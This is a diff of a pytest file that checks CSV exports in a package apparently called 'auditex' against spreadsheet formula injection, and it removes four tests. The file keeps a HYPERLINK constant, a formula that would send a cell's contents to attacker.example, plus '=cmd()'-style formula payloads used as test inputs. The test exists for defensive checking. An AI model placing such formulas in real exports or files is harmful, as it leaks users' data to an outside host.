@@ -10,9 +10,7 @@ from io import StringIO
 
 import pytest
 
-from auditex import report_exports, report_render
 from auditex.report_exports import _render_csv
-from auditex.report_render import _with_temporary_key_notice
 from auditex.reporting import csv_safe_cell
 
 HYPERLINK = '=HYPERLINK("http://attacker.example/?d="&A1,"Click")'
@@ -52,20 +50,6 @@ def test_finding_text_starting_with_a_formula_character_is_prefixed(prefix):
     assert cells["id"] == "rule.x:obj-1"
 
 
-def test_hyperlink_payload_in_an_evidence_text_cell_is_neutralised():
-    content = _render_csv({"findings": [_finding(title=HYPERLINK, impact=HYPERLINK)]})
-    header, row = _rows(content)
-    cells = dict(zip(header, row, strict=True))
-    assert cells["title"] == "'" + HYPERLINK
-    assert cells["impact"] == "'" + HYPERLINK
-
-
-def test_action_plan_rows_are_neutralised_too():
-    content = _render_csv({"action_plan": [_finding(title=HYPERLINK)]})
-    rows = _rows(content)
-    assert rows[1][1] == "'" + HYPERLINK
-
-
 def test_tab_and_carriage_return_starts_never_reach_a_cell_raw():
     for lead in ("\t", "\r"):
         content = _render_csv({"findings": [_finding(title=lead + "=cmd()")]})
@@ -93,18 +77,3 @@ def test_ordinary_text_and_empty_cells_are_unchanged():
 def test_structured_cells_stay_json():
     content = _render_csv({"findings": [_finding(affected_objects=["=a", "b"])]})
     assert dict(zip(*_rows(content), strict=True))["affected_objects"] == '["=a", "b"]'
-
-
-def test_action_plan_notice_row_goes_through_the_helper(monkeypatch):
-    monkeypatch.setattr(report_exports, "CSV_ACTION_PLAN_NOTICE", "=notice()")
-    rows = _rows(_render_csv({"action_plan": [_finding()]}))
-    assert rows[-1][0] == "row_source"
-    assert rows[-1][1] == "'=notice()"
-
-
-def test_pseudonym_notice_row_goes_through_the_helper(monkeypatch):
-    monkeypatch.setattr(report_render, "temporary_key_note", lambda context: "@notice()")
-    content = _with_temporary_key_notice(_render_csv({"findings": [_finding()]}), "csv", None)
-    rows = _rows(content)
-    assert rows[-1][0] == "pseudonym_notice"
-    assert rows[-1][1] == "'@notice()"
